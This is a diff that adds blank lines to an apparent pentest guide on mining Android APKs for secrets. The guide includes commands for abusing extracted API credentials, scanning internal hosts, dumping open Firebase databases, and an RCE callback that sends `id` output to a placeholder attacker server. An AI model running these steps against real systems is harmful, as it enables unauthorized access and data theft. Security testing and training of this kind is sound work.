@@ -20,11 +20,13 @@ Android APKs routinely embed plaintext credentials, internal IPs, API endpoints,
 ### Exploitation Methodology
 
 1. Obtain APK:
+
    ```bash
    adb pull /data/app/com.target.app-<hash>/base.apk
    ```
 
 2. Decompile:
+
    ```bash
    # Option A: apktool (smali output)
    apktool d target.apk -o decompiled/
@@ -34,6 +36,7 @@ Android APKs routinely embed plaintext credentials, internal IPs, API endpoints,
    ```
 
 3. Search decompiled source:
+
    ```bash
    # Broad credential search
    grep -ri "password\|api_key\|secret\|token\|credential" output/
@@ -49,12 +52,14 @@ Android APKs routinely embed plaintext credentials, internal IPs, API endpoints,
    ```
 
 4. Check XML resources and assets:
+
    ```bash
    grep -ri "api_key\|secret\|password" decompiled/res/values/strings.xml
    grep -ri "api_key\|secret" decompiled/assets/
    ```
 
 5. Use credentials directly against third-party platform:
+
    ```bash
    # SMS gateway credential abuse — send test message using extracted creds
    curl -X POST "https://sms-api.target-provider.com/v1/messages" \
@@ -73,6 +78,7 @@ Development/staging IPs in production APKs expose internal services running unau
 ### Exploitation Methodology
 
 1. Extract IPs and internal URLs:
+
    ```bash
    # Find IP address literals in source
    grep -rn "\b\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3}\b" output/
@@ -82,12 +88,14 @@ Development/staging IPs in production APKs expose internal services running unau
    ```
 
 2. Port scan and enumerate:
+
    ```bash
    nmap -sV -p- <DISCOVERED_IP>
    curl -s http://<DISCOVERED_IP>/
    ```
 
 3. Browse for admin tooling:
+
    ```bash
    curl -s http://<DISCOVERED_IP>/admin/
    curl -s http://<DISCOVERED_IP>/admsystem/
@@ -95,12 +103,14 @@ Development/staging IPs in production APKs expose internal services running unau
    ```
 
 4. Test for command execution:
+
    ```bash
    # OOB callback to confirm RCE
    curl http://<attacker-server>/rce-proof?out=$(id)
    ```
 
 5. **Cross-reference against production domains:**
+
    ```bash
    curl -s https://api.target.example.com/admsystem/
    curl -s https://api.target.example.com/tools/cron/html/cron.html
@@ -115,6 +125,7 @@ Development/staging IPs in production APKs expose internal services running unau
 ### Exploitation Methodology
 
 1. Search decompiled source for Firebase:
+
    ```bash
    jadx -d output/ target.apk
 
@@ -129,6 +140,7 @@ Development/staging IPs in production APKs expose internal services running unau
    ```
 
 2. Test Firebase database for public access:
+
    ```bash
    # Append .json to the database root URL
    curl -s "https://<project-id>.firebaseio.com/.json"
@@ -145,12 +157,14 @@ Development/staging IPs in production APKs expose internal services running unau
    ```
 
 3. Find and test unauthenticated API endpoints:
+
    ```bash
    grep -r "http://" output/ --include="*.java" | grep -v https
    curl http://api-server.target.example.com/users
    ```
 
 4. If data returned, scope full exposure:
+
    ```bash
    curl -s "https://<project-id>.firebaseio.com/.json" > firebase_dump.json
    jq 'keys' firebase_dump.json  # list top-level collections
